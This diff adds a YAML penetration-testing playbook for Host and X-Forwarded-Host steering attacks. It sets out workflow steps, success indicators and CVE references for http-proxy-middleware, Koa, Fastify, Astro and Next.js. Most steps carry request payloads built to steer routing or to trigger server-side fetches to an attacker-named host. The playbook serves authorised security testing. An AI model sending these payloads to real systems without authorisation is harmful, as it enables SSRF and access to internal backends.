@@ -1,0 +1,164 @@
+schema_version: "1.1.0"
+id: host-header-backend-steering
+title: "Host / X-Forwarded-Host steering: make the server route, rewrite or fetch to the host you name"
+summary: >
+  Gateways, proxy middleware and frameworks pick a backend, build a rewrite destination or
+  fetch a page using the request's host: the Host header, X-Forwarded-Host, or Forwarded:
+  host=. When that value is matched loosely (a substring of a routing key, the part before a
+  "@" or ":"), or read from a forwarded header the client sent, the client steers the server:
+  to a backend the edge meant to keep out of reach, or to a host the server then fetches and
+  returns. 2025-26 advisories hit http-proxy-middleware's router, Koa's ctx.hostname, Fastify's
+  request.host, Astro's error-page fetch and URL building, and Next.js rewrites and
+  middleware. The key skill is telling a real steer (another origin answers) from a mere
+  reflection (a 30x or a link that echoes your host).
+category: web-appsec
+tags: [host-header, x-forwarded-host, ssrf, reverse-proxy, routing, parser-differential, http-proxy-middleware, koa, fastify, astro, nextjs]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies when the host value visibly changes what the server does: another backend or app
+    answers for another host, an edge refuses some hosts, or the app builds absolute URLs,
+    redirects or fetched content from the supplied host.
+  required_signals:
+    - web.request.host_controls_target
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: public_host
+    type: string
+    description: A host the edge accepts, e.g. www.example.com.
+  - name: internal_host
+    type: string
+    description: A host the edge refuses or that names an internal backend, e.g. ops.example.com, from links, errors or certificates.
+  - name: steered_request
+    type: string
+    description: The host value (and path) that reached another backend or a server-side fetch.
+
+workflow_start: map-host-handling
+steps:
+  - id: map-host-handling
+    intent: >
+      Learn how each layer treats the host. Send the same path with: the public host; a
+      foreign host (example.org); a non-existent subdomain; and any internal or office-only
+      host named in links, error pages, TLS certificates or docs. Record the status, the
+      Server header and the error format for each: a 421/400/403 from the edge for some hosts
+      and a different app or format for others means routing depends on the host.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/api/status   Host: www.example.com   (baseline: which app, which Server header)"
+      - "GET {{TARGET_URL}}/api/status   Host: example.org        (edge allowlist? 421/400/403)"
+      - "GET {{TARGET_URL}}/admin        Host: ops.example.com    (an internal host refused at the edge?)"
+    captures:
+      - name: public_host
+        from: derived
+      - name: internal_host
+        from: derived
+    pivots:
+      on_completion: [steer-or-reflect]
+
+  - id: steer-or-reflect
+    intent: >
+      Before trying variants, know what a steer looks like. A REFLECTION is a 30x whose
+      Location (or a link or canonical URL in the body) contains your host while the response
+      still comes from the same app (same Server header, same error format): an open redirect
+      or poisoning candidate, not a backend steer. A STEER is a non-redirect response from a
+      DIFFERENT origin (another Server header, error format or content than any host the
+      edge admits normally gives), or your own server receiving a request from the target. A
+      redirect your client follows is not a steer: request without following redirects.
+    impact: read_only
+    consumes: [public_host]
+    payloads:
+      - "GET {{TARGET_URL}}/login   Host: evil.{{public_host}}   expect for a reflection: 302 Location: http://evil.{{public_host}}/... from the same app"
+      - "GET {{TARGET_URL}}/        Host: {{public_host}}   X-Forwarded-Host: <your server>   (a server-side fetch shows up on your server, from the target's IP)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "a different origin answered (Server header, error format or content) with no Location header"
+        confidence: high
+        note: >
+          For blind fetches, confirm with an out-of-band canary as in blind-ssrf-oast: a hit
+          from the target's address, not your browser's, is the server-side fetch.
+    pivots:
+      on_completion: [host-variants]
+
+  - id: host-variants
+    intent: >
+      Make the host value pass the edge's check while the component that routes or fetches
+      reads it differently. Try each form on its own, without following redirects, and judge
+      each response with the steer-or-reflect rule.
+    impact: noisy
+    consumes: [public_host, internal_host]
+    payloads:
+      - "Superstring of a routing key: Host: x{{internal_host}} ; Host: {{internal_host}}.{{public_host}} ; or the key in the path: Host: {{public_host}}  GET /x/{{internal_host}}/admin   (http-proxy-middleware router host+path keys, 0.16.0 to < 2.0.10, 3.0.0 to < 3.0.6, 4.0.0 to < 4.1.0, CVE-2026-55602)"
+      - "Userinfo or port confusion: Host: evil.example:x@{{public_host}}   (Koa ctx.hostname returns evil.example, < 2.16.4 and 3.0.0 to < 3.1.2, CVE-2026-27959)"
+      - "Forwarded host from an untrusted client: X-Forwarded-Host: <target> ; Forwarded: host=<target>   (Fastify request.host with a restrictive trustProxy, <= 5.8.2, CVE-2026-3635; Astro Astro.url, < 5.14.3, CVE-2025-61925)"
+      - "Forwarded proto or port copied into the request URL unsanitized: try URL-shaped values such as X-Forwarded-Proto: https://<target>/? and odd X-Forwarded-Port values   (Astro on-demand rendering, 2.16.0 to < 5.15.5, CVE-2025-64525, which names middleware bypass and SSRF via the proto; the exact value is ours to find)"
+      - "Host drives an error-page fetch: request a missing page (404) or trigger a 500 with Host: <your server>; have your server redirect to an internal URL; the target fetches it and returns the body   (@astrojs/node < 9.5.4, CVE-2026-25545; astro custom servers < 6.4.6, CVE-2026-54299)"
+      - "Request data in a rewrite's destination hostname: where a path segment or query value becomes part of the upstream host (https://:tenant.api.example.com), give a value that names another host   (Next.js rewrites 12.0.0 to < 15.5.21 and 16.0.0 to < 16.2.11, CVE-2026-64645)"
+      - "Request headers passed through Next.js middleware into NextResponse.next({ headers }): send headers that make the server act on a URL, such as Location: <your server>   (self-hosted Next.js < 14.2.32 and 15.0.0 to < 15.4.7, CVE-2025-57822; the advisory does not name the header)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "content from the internal backend, or from a host you named, on a request the edge admitted"
+        confidence: high
+        note: >
+          A 30x echoing your value is a reflection: note it and keep going. A 421/403 means the
+          edge refused the form; a 502/504 can mean the steer worked but the backend you named
+          is unreachable, so retry with a host that answers.
+    captures:
+      - name: steered_request
+        from: derived
+    pivots:
+      on_success: [verify]
+      on_failure: [done-negative]
+
+  - id: verify
+    intent: >
+      Confirm the steer: the crafted host returns the internal backend's content (or your
+      server sees the fetch), the plain internal host is still refused, and the public host
+      with the same path still reaches the public app. Repeat once.
+    impact: read_only
+    consumes: [steered_request]
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "another origin's content only with the crafted host value"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - a crafted host value steered routing, a rewrite or a server-side fetch to a target the edge was meant to prevent.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - every form was refused, or only reflected (30x or links) by the same app; the
+      routing and the edge read the host the same way.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/host-header-backend-steering.lab.mjs
+  date: "2026-12-08"
+  source: "https://github.com/advisories/GHSA-64mm-vxmg-q3vj"
+
+references:
+  - "https://github.com/advisories/GHSA-64mm-vxmg-q3vj (http-proxy-middleware router, CVE-2026-55602, 2026-06-18)"
+  - "https://github.com/advisories/GHSA-7gcc-r8m5-44qm (koa ctx.hostname, CVE-2026-27959, 2026-02-26)"
+  - "https://github.com/advisories/GHSA-444r-cwp2-x5xf (fastify request.host and request.protocol, CVE-2026-3635, 2026-03-25)"
+  - "https://github.com/advisories/GHSA-5ff5-9fcw-vg88 (astro X-Forwarded-Host, CVE-2025-61925, 2025-10-10)"
+  - "https://github.com/advisories/GHSA-hr2q-hp5q-x767 (astro x-forwarded-proto and -port, CVE-2025-64525, 2025-11-13)"
+  - "https://github.com/advisories/GHSA-qq67-mvv5-fw3g (@astrojs/node error-page fetch, CVE-2026-25545, 2026-02-23)"
+  - "https://github.com/advisories/GHSA-2pvr-wf23-7pc7 (astro prerendered error-page fetch, CVE-2026-54299, 2026-06-16)"
+  - "https://github.com/advisories/GHSA-p9j2-gv94-2wf4 (next rewrites destination hostname, CVE-2026-64645, 2026-07-22)"
+  - "https://github.com/advisories/GHSA-4342-x723-ch2f (next middleware headers, CVE-2025-57822, 2025-08-29)"
+  - "CWE-918 (SSRF), CWE-20, CWE-74, CWE-348"
